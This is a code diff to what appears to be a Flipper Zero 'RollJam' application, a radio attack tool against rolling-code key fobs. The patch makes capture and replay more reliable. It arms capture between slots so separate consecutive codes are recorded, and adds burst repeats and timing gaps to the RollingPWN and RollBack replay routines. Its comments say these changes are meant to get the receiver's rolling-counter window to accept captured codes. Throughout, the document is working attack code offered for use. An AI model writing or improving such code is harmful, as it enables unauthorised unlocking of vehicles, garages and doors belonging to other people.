@@ -392,6 +392,12 @@ static volatile float    g_rssi_threshold = 0.0f; // 0 dBm = nothing passes pre-
 static volatile bool     g_frame_strong   = false;
 static volatile uint32_t g_rssi_samples   = 0;
 
+// Continuous-capture arming. When false the RX ISR drops every edge (the scene is
+// between slots, waiting for the fob to be released) WITHOUT disturbing the
+// current target buffer, so the just-captured frame stays intact for decode +
+// cleanup. Set true by a fresh capture start and by the scene once release is seen.
+static volatile bool     g_capture_armed  = true;
+
 void rolljam_capture_sample_rssi(RollJamApp* app) {
     if(!app->raw_capture_active || !app->radio_device) return;
     float r = subghz_devices_get_rssi(app->radio_device);
@@ -431,11 +437,38 @@ bool rolljam_capture_seed_ready(void) {
     return g_rssi_samples > (uint32_t)RJ_SEED_SAMPLES;
 }
 
+void rolljam_capture_set_armed(bool armed) {
+    g_capture_armed = armed;
+}
+
+// Point the live RX at a new slot and reset the frame state, WITHOUT restarting
+// RX (so the one-time squelch seed persists across the whole N-code sequence).
+void rolljam_capture_retarget(RawSignal* target) {
+    if(!target) return;
+    target->size           = 0;
+    target->valid          = false;
+    g_cap.target           = target;
+    g_cap.state            = CapWaiting;
+    g_cap.valid_count      = 0;
+    g_cap.total_count      = 0;
+    g_cap.continuous_count = 0;
+    g_frame_strong         = false;
+}
+
+// True while the fob is actively transmitting (RSSI above the seeded squelch).
+// The scene polls this to wait for the key to be RELEASED before arming the next
+// slot, so one long press can't fill two slots with the same rolling counter.
+bool rolljam_capture_signal_present(void) {
+    return (g_rssi_samples > (uint32_t)RJ_SEED_SAMPLES) && (g_rssi_now > g_rssi_threshold);
+}
+
 static void capture_rx_callback(bool level, uint32_t duration, void* context) {
     RollJamApp* app = context;
 
     if(!app->raw_capture_active) return;
     if(g_cap.state == CapDone)   return;
+    // Disarmed between slots: ignore every edge, leave the current buffer alone.
+    if(!g_capture_armed)         return;
 
     g_cap.callback_count++;
 
@@ -578,6 +611,7 @@ static void rolljam_capture_start_target(RollJamApp* app, RawSignal* target) {
     g_rssi_threshold = 0.0f;    // nothing passes until seeding completes
     g_frame_strong   = false;
     g_rssi_samples   = 0;
+    g_capture_armed  = true;
 
     target->size  = 0;
     target->valid = false;
@@ -806,13 +840,15 @@ void rolljam_transmit_signal(RollJamApp* app, RawSignal* signal) {
         FURI_LOG_E(TAG, "TX: no valid signal");
         return;
     }
-    FURI_LOG_I(TAG, "TX: %d samples at %lu Hz (3x)", (int)signal->size, app->frequency);
+    uint8_t reps = app->tx_burst ? app->tx_burst : 3;
+    FURI_LOG_I(TAG, "TX: %d samples at %lu Hz (%dx)", (int)signal->size, app->frequency, (int)reps);
 
     rolljam_tx_setup(app);
-    for(int tx_repeat = 0; tx_repeat < 3; tx_repeat++) {
+    for(uint8_t tx_repeat = 0; tx_repeat < reps; tx_repeat++) {
         if(!rolljam_tx_one(app, signal)) break;
-        FURI_LOG_I(TAG, "TX: repeat %d done (%d/%d)", tx_repeat, (int)g_tx.index, (int)signal->size);
-        if(tx_repeat < 2) furi_delay_ms(50);
+        FURI_LOG_I(TAG, "TX: repeat %d/%d done (%d/%d)",
+                   (int)(tx_repeat + 1), (int)reps, (int)g_tx.index, (int)signal->size);
+        if(tx_repeat + 1 < reps) furi_delay_ms(50);
     }
     subghz_devices_idle(app->radio_device);
     FURI_LOG_I(TAG, "TX: all repeats done");
@@ -823,18 +859,27 @@ void rolljam_pwn_replay(RollJamApp* app) {
         FURI_LOG_E(TAG, "PWN replay: nothing captured");
         return;
     }
-    FURI_LOG_I(TAG, "PWN replay: %d codes in sequence", (int)app->pwn_captured);
+    uint8_t  burst = app->tx_burst ? app->tx_burst : 1;
+    uint32_t gap   = app->tx_gap_ms ? app->tx_gap_ms : 40;
+    FURI_LOG_I(TAG, "PWN replay: %d codes x%d burst, %lums gap",
+               (int)app->pwn_captured, (int)burst, (unsigned long)gap);
     rolljam_tx_setup(app);
 
     // RollingPWN / RollBack: replay the captured consecutive codes back-to-back,
-    // in the ORIGINAL order, so the receiver's rolling-counter window re-accepts them.
+    // in the ORIGINAL order, so the receiver's rolling-counter window re-accepts
+    // them. Each code is sent `burst` times (the receiver dedups the repeats on
+    // counter, exactly as it does a real fob's redundant frames) so one dropped
+    // frame can't break the consecutive run; codes are `gap` ms apart.
     for(uint8_t i = 0; i < app->pwn_captured && i < ROLLJAM_PWN_MAX; i++) {
         RawSignal* s = &app->pwn_seq[i];
         if(!s->valid || s->size == 0) continue;
-        rolljam_tx_one(app, s);
-        FURI_LOG_I(TAG, "PWN replay: sent code %d/%d (%d samples)",
-                   (int)(i + 1), (int)app->pwn_captured, (int)s->size);
-        furi_delay_ms(40);
+        for(uint8_t b = 0; b < burst; b++) {
+            rolljam_tx_one(app, s);
+            if(b + 1 < burst) furi_delay_ms(20);
+        }
+        FURI_LOG_I(TAG, "PWN replay: sent code %d/%d x%d (%d samples)",
+                   (int)(i + 1), (int)app->pwn_captured, (int)burst, (int)s->size);
+        if(i + 1 < app->pwn_captured) furi_delay_ms(gap);
     }
     subghz_devices_idle(app->radio_device);
     FURI_LOG_I(TAG, "PWN replay: sequence done");
@@ -846,8 +891,11 @@ void rolljam_rollback_replay(RollJamApp* app, bool reverse, uint8_t repeat) {
         return;
     }
     if(repeat == 0) repeat = 1;
-    FURI_LOG_I(TAG, "RollBack replay: %d codes x%d (%s)",
-               (int)app->pwn_captured, (int)repeat, reverse ? "reverse" : "forward");
+    uint8_t  burst = app->tx_burst ? app->tx_burst : 1;
+    uint32_t gap   = app->tx_gap_ms ? app->tx_gap_ms : 40;
+    FURI_LOG_I(TAG, "RollBack replay: %d codes x%d pass x%d burst %lums gap (%s)",
+               (int)app->pwn_captured, (int)repeat, (int)burst, (unsigned long)gap,
+               reverse ? "reverse" : "forward");
     rolljam_tx_setup(app);
 
     for(uint8_t r = 0; r < repeat; r++) {
@@ -855,12 +903,15 @@ void rolljam_rollback_replay(RollJamApp* app, bool reverse, uint8_t repeat) {
             uint8_t i = reverse ? (uint8_t)(app->pwn_captured - 1 - k) : k;
             RawSignal* s = &app->pwn_seq[i];
             if(!s->valid || s->size == 0) continue; // skip invalid/empty slots
-            rolljam_tx_one(app, s);
-            FURI_LOG_I(TAG, "RollBack replay: pass %d slot %d (%d samples)",
-                       (int)(r + 1), (int)i, (int)s->size);
-            furi_delay_ms(40);
+            for(uint8_t b = 0; b < burst; b++) {
+                rolljam_tx_one(app, s);
+                if(b + 1 < burst) furi_delay_ms(20);
+            }
+            FURI_LOG_I(TAG, "RollBack replay: pass %d slot %d x%d (%d samples)",
+                       (int)(r + 1), (int)i, (int)burst, (int)s->size);
+            if(k + 1 < app->pwn_captured) furi_delay_ms(gap);
         }
-        if(r + 1 < repeat) furi_delay_ms(60);
+        if(r + 1 < repeat) furi_delay_ms(gap + 40);
     }
     subghz_devices_idle(app->radio_device);
     FURI_LOG_I(TAG, "RollBack replay: done");
